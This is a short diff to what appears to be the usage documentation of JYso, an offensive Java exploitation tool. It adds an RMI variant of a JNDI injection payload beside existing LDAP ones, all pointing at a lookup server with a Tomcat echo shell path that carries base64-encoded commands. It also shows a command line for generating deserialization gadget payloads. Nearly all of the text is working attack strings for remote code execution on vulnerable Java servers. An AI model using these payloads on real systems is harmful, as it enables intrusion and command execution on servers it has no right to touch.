@@ -41,6 +41,10 @@ ${jndi:ldap://127.0.0.1:1389/TomcatBypass/M-EX-TomcatEcho}
 ${jndi:ldap://127.0.0.1:1389/TomcatBypass/M-EX-TomcatEcho/shell/[base64_encoding:-ch cmd]}
 ```
 
+```
+${jndi:rmi://127.0.0.1:1389/TomcatBypass/M-EX-TomcatEcho/shell/[base64_encoding:-ch cmd]}
+```
+
 + ysoserial
 ```
 java -jar JYso-[version].jar -y -g [Gadget] -p "EX-TomcatEcho" -ch "cmd"
